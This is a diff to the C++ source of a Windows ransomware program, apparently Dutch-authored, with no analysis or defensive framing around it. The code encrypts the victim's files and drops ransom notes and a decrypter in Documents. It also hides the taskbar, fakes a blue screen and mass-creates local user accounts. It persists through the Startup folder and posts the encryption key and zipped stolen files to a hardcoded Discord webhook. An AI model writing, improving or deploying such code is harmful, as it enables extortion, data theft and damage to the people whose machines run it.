@@ -44,6 +44,7 @@ L"https://discord.com/api/webhooks/1581315147379515394/cq_aE8xmRuFOB3sf7VfSEuKyK
 
 #define MAX_FILE  (25u*1024*1024)
 #define HARD_CAP  (150000ULL)
+#define ENC_WAIT  (200000ULL)
 #define EXT       L".GETFUCKED"
 
 static string  g_report, g_log, g_keyHex, g_ip, g_geo, g_pc;
@@ -52,8 +53,10 @@ static volatile bool g_meltStop=false;
 static volatile bool g_encDone=false;
 static volatile LONG g_count=0;
 static HWND    g_taskbar=NULL;
-static wstring g_state, g_dir, g_startup;
+static wstring g_state, g_dir, g_startup, g_docs;
 static vector<wstring> g_made;
+
+static bool WriteAll(const wstring& p,const BYTE* d,DWORD n);
 
 // ---------- log ----------
 static void FlushLog(){
@@ -61,8 +64,6 @@ static void FlushLog(){
     wstring p=wstring(t)+L"~ns_enc.log";
     WriteAll(p,(const BYTE*)g_log.data(),(DWORD)g_log.size());
 }
-
-static void WriteAllFwd(const wstring& p,const BYTE* d,DWORD n);
 
 static void Log(const char* f,...){
     char b[700]; va_list a; va_start(a,f);
@@ -167,7 +168,6 @@ static bool WriteAll(const wstring& p,const BYTE* d,DWORD n){
     DWORD w=0; BOOL ok=WriteFile(h,d,n,&w,NULL);
     CloseHandle(h); return ok&&w==n;
 }
-static void WriteAllFwd(const wstring& p,const BYTE* d,DWORD n){ WriteAll(p,d,n); }
 
 static string JStr(const string& s){
     string o="\"";
@@ -1060,7 +1060,7 @@ static const wchar_t* g_word[]={
 static void MakeUsers(){
     set<wstring> seen;
     int n=0, guard=0, fail=0;
-    Log("users start");
+    Log("users start admin=%d",(int)IsUserAnAdmin());
     while(n<100&&guard<5000){
         guard++;
         wstring u=g_sym[rand()%20];
@@ -1082,6 +1082,7 @@ static void MakeUsers(){
             fail++;
             Log("user FAIL %s code=%lu parm=%lu",
                 Narrow(u).c_str(),(unsigned long)r,(unsigned long)p);
+            if(r==ERROR_ACCESS_DENIED&&fail<4) Sleep(400);
             continue;
         }
         LOCALGROUP_MEMBERS_INFO_3 m{};
@@ -1093,6 +1094,8 @@ static void MakeUsers(){
     }
     Log("users klaar: %d gemaakt, %d mislukt",n,fail);
 }
+
+static DWORD WINAPI UserThread(LPVOID){ MakeUsers(); return 0; }
 
 static void KillUsers(){
     int ok=0,fail=0;
@@ -1180,6 +1183,8 @@ static void Finish(){
     ThemeReset();
     DeleteFileW((g_dir+L"\\message.txt").c_str());
     DeleteFileW(g_startup.c_str());
+    DeleteFileW((g_docs+L"\\decrypt.exe").c_str());
+    DeleteFileW((g_docs+L"\\READ_ME.txt").c_str());
     DeleteFileW(g_state.c_str());
     HKEY k;
     if(!RegOpenKeyExW(HKEY_CURRENT_USER,
@@ -1270,7 +1275,7 @@ static LRESULT CALLBACK RansomProc(HWND h,UINT m,WPARAM w,LPARAM l){
         return 0;
     case WM_CLOSE: return 0;
     }
-    return DefWindowProcW(h,m,w,h ? l : l);
+    return DefWindowProcW(h,m,w,l);
 }
 
 // ---------- stages ----------
@@ -1360,7 +1365,15 @@ static void StageOne(){
     GetModuleFileNameW(NULL,self,MAX_PATH);
     CreateDirectoryW(g_dir.c_str(),NULL);
     CopyFileW(self,(g_dir+L"\\troll.exe").c_str(),FALSE);
-    CopyFileW(self,(g_dir+L"\\decrypt.exe").c_str(),FALSE);
+
+    // decrypter + uitleg vroeg in Documenten zetten, voor de encryptie begint
+    CopyFileW(self,(g_docs+L"\\decrypt.exe").c_str(),FALSE);
+    Log("decrypt.exe in Documenten: %s",
+        GetFileAttributesW((g_docs+L"\\decrypt.exe").c_str())!=INVALID_FILE_ATTRIBUTES?"OK":"FAIL");
+    string doc="YOUR FILES HAS BEEN ENCRYPTED\r\n\r\n"
+        "Open decrypt.exe in deze map en voer de key in.\r\n"
+        "De key staat ook in de Discord-webhook.\r\n\r\ndm @fjv7 on discord\r\n";
+    WriteAll(g_docs+L"\\READ_ME.txt",(BYTE*)doc.data(),(DWORD)doc.size());
 
     g_taskbar=FindWindowW(L"Shell_TrayWnd",NULL);
     if(g_taskbar) ShowWindow(g_taskbar,SW_HIDE);
@@ -1413,13 +1426,19 @@ static void StageOne(){
     if(MakeZip(loot,zip)) PostFile(content,zip,"troll_"+g_pc+".zip");
     else Post(content+"\n\nzip FAIL:\n```\n"+g_log.substr(0,1400)+"\n```");
 
-    while(!g_encDone) Sleep(200);
+    ULONGLONG t0=GetTickCount64();
+    while(!g_encDone&&GetTickCount64()-t0<ENC_WAIT) Sleep(200);
+    if(!g_encDone) Log("enc timeout na %llu ms",(unsigned long long)(GetTickCount64()-t0));
     g_meltStop=true;
     Sleep(400);
     Bsod(6000);
 
     ThemeRed();
-    MakeUsers();
+    HANDLE ut=CreateThread(NULL,0,UserThread,NULL,0,NULL);
+    WaitForSingleObject(ut,120000);
+    CloseHandle(ut);
+    if(g_made.empty()) Log("GEEN profielen aangemaakt");
+
     SaveState();
 
     wchar_t up[MAX_PATH]={0};
@@ -1427,11 +1446,13 @@ static void StageOne(){
     string body="YOUR FILES HAS BEEN ENCRYPTED\r\n\r\nkey: "+g_keyHex
         +"\r\nfiles: "+to_string(g_count)
         +"\r\n\r\nWerkt de popup niet? Start dan:\r\n"
-        +Narrow(g_dir)+"\\decrypt.exe\r\n\r\ndm @fjv7 on discord\r\n";
+        +Narrow(g_docs)+"\\decrypt.exe\r\n\r\ndm @fjv7 on discord\r\n";
     WriteAll(wstring(up)+L"\\Desktop\\READ_ME.txt",(BYTE*)body.data(),(DWORD)body.size());
+    WriteAll(g_docs+L"\\READ_ME.txt",(BYTE*)body.data(),(DWORD)body.size());
 
     Post("! encryptie klaar\npc name: "+g_pc+"\nfiles: "+to_string(g_count)
-        +"\nkey: "+g_keyHex+"\n\n```\n"+g_log.substr(g_log.size()>1200?g_log.size()-1200:0)+"\n```");
+        +"\nusers: "+to_string(g_made.size())+"\nkey: "+g_keyHex
+        +"\n\n```\n"+g_log.substr(g_log.size()>1200?g_log.size()-1200:0)+"\n```");
 
     Persist();
     Sleep(500);
@@ -1449,6 +1470,10 @@ int WINAPI wWinMain(HINSTANCE hi,HINSTANCE,LPWSTR,int){
     g_dir=wstring(lad)+L"\\NoEsc";
     g_state=g_dir+L"\\state.txt";
     g_startup=Expand(L"%APPDATA%\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\NoEsc.exe");
+
+    wchar_t dcs[MAX_PATH]={0};
+    SHGetFolderPathW(NULL,CSIDL_PERSONAL,0,0,dcs);
+    g_docs=wstring(dcs);
 
     bool dec=(wcsstr(self,L"decrypt")!=NULL)||
              ((GetCommandLineW()!=NULL)&&(wcsstr(GetCommandLineW(),L"--dec")!=NULL));
